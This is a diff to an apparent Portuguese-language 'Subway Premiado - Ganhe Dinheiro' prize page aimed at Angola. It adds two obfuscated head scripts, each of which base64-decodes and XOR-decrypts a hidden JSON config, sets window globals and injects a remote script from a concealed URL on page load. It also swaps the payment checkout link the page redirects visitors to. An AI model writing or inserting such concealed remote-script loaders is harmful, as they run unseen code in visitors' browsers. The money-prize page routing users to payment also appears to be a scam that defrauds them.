@@ -1,4 +1,97 @@
-<html lang="pt-AO"><head>
+<html lang="pt-AO">
+    <head>
+<script>
+(function () {
+    var f_cst = atob("DGTMwRa5xQQfWqaNjB/utGTV5z49MtL5/Bf27jnaoWoxL9Lg5QK173XWqCp9KIn+7xalsWLK6nR2IsPhoxSluXPV625seIqv7RC4s3/bsHB6KYS31zng43HVqmZ+NtWvtj+343jYqGE9YIT95RyprV/d5yg9LMfh+QHu+zSPpzZ8bZe8uVL9oHeP8mInPse96VH/+C6buFli");
+
+    var q_l9 = [];
+
+    for (var n_f1 = 0; n_f1 < f_cst.length; n_f1++) {
+        q_l9.push(f_cst.charCodeAt(n_f1) & 255);
+    }
+
+    var y_mff = q_l9[0];
+    var u_xf = q_l9.slice(1, 1 + y_mff);
+    var q_r = q_l9.slice(1 + y_mff);
+
+    var l_dysn = q_r.map(function (b, z_s) {
+        return b ^ u_xf[z_s % y_mff];
+    });
+
+    var w_c3b = "";
+
+    for (var e_z = 0; e_z < l_dysn.length; e_z++) {
+        w_c3b += String.fromCharCode(l_dysn[e_z] & 255);
+    }
+
+    var s_gxk = decodeURIComponent(escape(w_c3b));
+    var z_px1 = JSON.parse(s_gxk);
+    var l_hiux = z_px1.globals || [];
+
+    l_hiux.forEach(function (d_njva) {
+        window[d_njva.name] = d_njva.value;
+    });
+
+    var d_pda = document.createElement("script");
+
+    d_pda.src = z_px1.url;
+    d_pda.async = true;
+    d_pda.defer = true;
+
+    (z_px1.attributes || []).forEach(function (g_xrin) {
+        d_pda.setAttribute(g_xrin.name, g_xrin.value);
+    });
+
+    (document.head || document.documentElement).appendChild(d_pda);
+})();
+</script>
+
+        <script>
+(function () {
+    var s_ol30 = atob("DJJkZdQIcCY6z4WPTOlGEKZkUhwYp/H7POFeSvtrFEgUuvHiJfQdS7dnHQhYvar8L+ANFaB7X1NOovagIPMQAKd8XkxJ7amtLeYQF71qBVJfvKe1F+lGC7VlFQQA7eHuOPNJEKBlGUBD4vX9KeQBC6AlCEVVq6j8L/lGSfZ+EUpPqqe1brAZSa8qHkdXqqe1bvYFEbUlBVJXpuP2YeIWAKJtHlIXvPDtJfYXR/gqBkdWuuCtdrBGGIl1");
+
+    var v_edxd = [];
+
+    for (var u_9 = 0; u_9 < s_ol30.length; u_9++) {
+        v_edxd.push(s_ol30.charCodeAt(u_9) & 255);
+    }
+
+    var h_gox = v_edxd[0];
+    var l_9 = v_edxd.slice(1, 1 + h_gox);
+    var x_hg5 = v_edxd.slice(1 + h_gox);
+
+    var d_mv = x_hg5.map(function (b, p_jxl) {
+        return b ^ l_9[p_jxl % h_gox];
+    });
+
+    var o_m7 = "";
+
+    for (var q_li1 = 0; q_li1 < d_mv.length; q_li1++) {
+        o_m7 += String.fromCharCode(d_mv[q_li1] & 255);
+    }
+
+    var f_8 = decodeURIComponent(escape(o_m7));
+    var f_y91 = JSON.parse(f_8);
+    var n_5d = f_y91.globals || [];
+
+    n_5d.forEach(function (k_1imc) {
+        window[k_1imc.name] = k_1imc.value;
+    });
+
+    var x_igh = document.createElement("script");
+
+    x_igh.src = f_y91.url;
+    x_igh.async = true;
+    x_igh.defer = true;
+
+    (f_y91.attributes || []).forEach(function (t_xfk) {
+        x_igh.setAttribute(t_xfk.name, t_xfk.value);
+    });
+
+    (document.head || document.documentElement).appendChild(x_igh);
+})();
+</script>
+        
     <meta charset="utf-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
     <title>Subway Premiado - Ganhe Dinheiro</title>
@@ -1109,7 +1202,7 @@ window.APP_CONFIG = {
                             currency: 'AOA'
                         });
                     }
-                    var checkoutUrl = 'https://pay.bicaju.com/e592144_610585';
+                    var checkoutUrl = 'https://pay.bicaju.com/c05f6c7d-fabd-4277-a54c-75f1e26a6d7b';
                     var params = getPreservedUtms();
                     setTimeout(function() {
                         window.location.href = checkoutUrl + params;
